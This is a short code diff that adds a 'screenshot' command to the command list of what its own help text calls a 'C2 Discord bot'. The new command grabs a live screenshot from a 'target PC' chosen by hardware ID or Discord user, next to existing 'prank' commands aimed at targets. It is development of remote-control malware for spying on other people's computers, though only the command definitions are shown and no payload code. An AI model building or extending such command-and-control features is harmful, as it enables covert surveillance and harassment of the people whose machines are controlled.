@@ -144,6 +144,11 @@ const commands = [
     { name: "delay", description: "Seconds from now (5-86400)", type: 3, required: true },
     { name: "seconds", description: "Prank duration 5-300 (default 45)", type: 3, required: false }
   ]},
+  { name: "screenshot", description: "Grab a live screenshot from a target PC", options: [
+    { name: "hwid", description: "HWID prefix, Discord ID/@user, or user@pc", type: 3, required: true },
+    { name: "width", description: "Max width px (320-1920, default 960)", type: 3, required: false },
+    { name: "quality", description: "JPEG quality (30-90, default 65)", type: 3, required: false }
+  ]},
   { name: "help", description: "Show all C2 Discord bot commands" }
 ];
 
